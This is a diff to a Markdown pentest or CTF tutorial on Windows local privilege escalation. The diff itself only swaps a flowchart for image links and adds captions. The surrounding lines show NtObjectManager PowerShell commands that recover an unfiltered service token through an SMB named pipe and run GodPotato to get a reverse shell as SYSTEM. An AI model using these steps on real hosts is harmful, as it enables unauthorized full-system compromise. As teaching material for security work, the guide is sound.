@@ -1016,15 +1016,8 @@ From here you are in the normal SeImpersonate scenario: choose the Potato that f
 
 📌 **Why it works:** When the service starts, Windows creates a logon session for the account, and **LSASS** keeps the first token made in it. That is the original token, before the filtering. When you open a named pipe through `\\localhost\pipe\...`, the connection goes over **SMB**, and the SMB client runs in the kernel and authenticates with the token saved for the session, not with your process's token. So when your pipe impersonates the client, you get the original token.
 
-```mermaid
-flowchart TD
-    A[Shell as svc_sql<br/>filtered token] --> B[Create a named pipe and wait]
-    B --> C["Open it from localhost over SMB"]
-    C --> D[The kernel uses the original token<br/>saved in LSASS]
-    D --> E[Impersonate the client<br/>= a token with SeImpersonate]
-    E --> F[Run GodPotato with that token]
-    F --> S[NT AUTHORITY\SYSTEM]
-```
+![The scenario step by step](../images/diag-lpe-pipe-flow-en.png)
+*The whole flow: the first 3 steps use the filtered token, and from step 4 you hold the original token, which has SeImpersonate*
 
 #### 1) Prepare the module on your machine and copy it over
 
@@ -1043,6 +1036,8 @@ cd .\<VERSION>            # a folder named after the version, 2.0.1 for example
 Import-Module .\NtObjectManager.psm1
 ```
 
+💡 **If the PowerShell Gallery is not available:** build the module yourself from the repo in Visual Studio, with the **Release** configuration.
+
 #### 2) Get the original token
 
 ```powershell
@@ -1059,6 +1054,9 @@ $token.Privileges | ft Name, Attributes, DisplayName
 
 📌 **Explanation:** `New-NtNamedPipeFile` creates the pipe, `Start-Job` makes it wait in the background so your shell does not hang, and `Get-NtFile` is the client that connects. `Impersonate()` impersonates the client, and `Get-NtToken -Impersonation` takes a copy of the token. If you connect with `\\.\pipe\` instead of `\\localhost\pipe\`, the connection does not go over SMB and you do not get the original token.
 
+![The token before and after the named pipe](../images/diag-lpe-pipe-tokens.png)
+*The same account with a different token: the shell has no SeImpersonate, and the token that comes back from the pipe does (an illustration, with output shortened from the 0xdf post)*
+
 #### 3) Test the token, then go to SYSTEM
 
 ```powershell
@@ -1073,6 +1071,9 @@ New-Win32Process -CommandLine 'C:\ProgramData\gp.exe -cmd "powershell -ep bypass
 ```
 
 📌 **Explanation:** `New-Win32Process -Token` starts a new process with the original token, while your first shell stays filtered. That is why GodPotato has to be started from here with `-Token`, not directly from the shell. The reverse shell reaches you as `nt authority\system`.
+
+![From the token to SYSTEM](../images/diag-lpe-pipe-system.png)
+*GodPotato runs with the recovered token, and the reverse shell arrives as SYSTEM (an illustration, with output shortened from the 0xdf post)*
 
 #### Alternative: if you know the account's password
 
